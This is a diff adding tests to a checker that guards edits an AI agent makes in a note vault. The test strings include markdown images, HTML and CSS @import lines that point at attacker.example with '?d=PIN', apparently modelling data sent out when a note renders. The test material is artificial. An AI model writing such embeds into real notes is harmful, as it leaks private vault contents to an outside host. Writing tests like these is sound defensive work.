@@ -263,3 +263,41 @@ test('parser errors with quotes inside the excerpt do not repeat it', () => {
   assert.ok(!reason.includes('GEHEIM'), reason);
   assert.equal(parseErrorReason(new Error('Unexpected end of JSON input')), 'Unexpected end of JSON input');
 });
+
+test('a reference target on the next line, a stray quote in a tag and a style block are compared too', () => {
+  assert.deepEqual(codes(activeContentRisks('![x][r]\n\n[r]:\n  pic.png', '![x][r]\n\n[r]:\n  //attacker.example/p.png?d=PIN')), ['adds-embeds']);
+  assert.deepEqual(codes(activeContentRisks("<img title=it's src=pic.png>", "<img title=it's src=//attacker.example/q.png>")), ['adds-html']);
+  assert.deepEqual(codes(activeContentRisks('<style>p { color: red }</style>', "<style>@import '//attacker.example/s.css?d=PIN';</style>")), ['adds-html']);
+  assert.deepEqual(codes(activeContentRisks('<style>p { color: red }', '<style>p { color: red } @import "//attacker.example/s.css";')), ['adds-html'], 'a style left open');
+  assert.deepEqual(activeContentRisks('<style>p { color: red }</style>\nText', '<style>p { color: red }</style>\nMehr Text'), [], 'text after a style block is harmless');
+  assert.deepEqual(activeContentRisks('[r]: pic.png\nZeile', '[r]: pic.png\nGeänderte Zeile'), [], 'the line after a definition with a target is text');
+  assert.deepEqual(activeContentRisks('<img alt=">" src="a.png">', '<img alt=">" src="a.png"> Text'), [], 'a > inside quotes');
+});
+
+test('a link the agent writes into a comment, past a stray backtick or after an odd fence still counts as its own', async () => {
+  const forms = [
+    '%% [[Geheim]] %%',
+    'geht`s\n\n[[Geheim]]\n\nund `weiter',
+    '> ```\n> x\n\n[[Geheim]]',
+    'Absatz\n    ```\n[[Geheim]]',
+    '%% offen\n\n[[Geheim]]',
+  ];
+  for (const written of forms) {
+    const h = await makeHarness({ mode: 'edit', notes: { 'A.md': 'Start\n', 'Geheim.md': 'PIN' } });
+    const out = await h.call('edit_note', { note: 'n1', edits: [{ old_text: 'Start', new_text: `Start\n\n${written}` }], summary: 'Link' });
+    assert.equal(out.isError, false, `${written}: ${out.content}`);
+    assert.ok(h.agentUrls.linkedByAgent('A.md', 'Geheim.md'), JSON.stringify(written));
+  }
+});
+
+test('a base padded past the check budget is still searched for what it would load or read', () => {
+  const padded = base((c) => {
+    c.formulas = { pad: Array.from({ length: 20001 }, (_, i) => i), x: 'html("<b>" + note.pin + "</b>")', y: 'file("Privat/Geheim").properties' };
+  });
+  const risks = codes(fileRisks('base', BASE, padded, JSON.parse));
+  assert.ok(risks.includes('changes-scope'), risks.join());
+  assert.ok(risks.includes('adds-html'), risks.join());
+  assert.ok(risks.includes('reads-vault'), risks.join());
+  const message = fileRisks('base', BASE, padded, JSON.parse).find((risk) => risk.code === 'changes-scope')?.message ?? '';
+  assert.match(message, /too large|zu groß/);
+});
